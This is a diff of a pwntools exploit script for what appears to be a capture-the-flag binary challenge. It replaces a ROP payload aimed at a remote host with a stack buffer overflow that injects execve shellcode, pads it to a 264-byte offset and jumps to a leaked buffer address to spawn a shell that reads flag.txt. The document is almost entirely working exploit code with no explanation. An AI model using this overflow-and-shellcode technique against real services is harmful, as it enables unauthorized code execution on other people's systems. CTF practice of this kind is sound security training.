@@ -1,27 +1,30 @@
-#!/usr/bin/env python3
-
 from pwn import *
 
 BINARY = './dist/chall'
-HOST = 'chall.agrihack.my.id'
-PORT = 31606
-
 elf = context.binary = ELF(BINARY)
 
-# p = connect(HOST, PORT)
-p = process(BINARY)
+HOST = "127.0.0.1"
+PORT = 31822
 
-pop_rbp_ret = 0x40118d
-bss_writable = 0x404020 + 0x98
-win_skipped = 0x4011d2
+# p = process(BINARY)
+p = connect(HOST, PORT)
 
-payload = flat([
-    b'A'*40,
-    pop_rbp_ret,
-    bss_writable,
-    win_skipped
- ])
+OFFSET = 264
 
-p.sendline(payload)
+p.recvuntil(b'0x')
+buf_addr = int(p.recvline().strip(), 16)
 
+shellcode = asm(shellcraft.amd64.linux.execve(
+    '/bin/sh',
+    ['/bin/sh', '-c', 'cat flag.txt'],
+    None
+))
+
+payload = flat(
+        shellcode,
+        b'A'*(OFFSET - len(shellcode)),
+        buf_addr
+)
+
+p.sendlineafter(b'payload: ', payload)
 p.interactive()
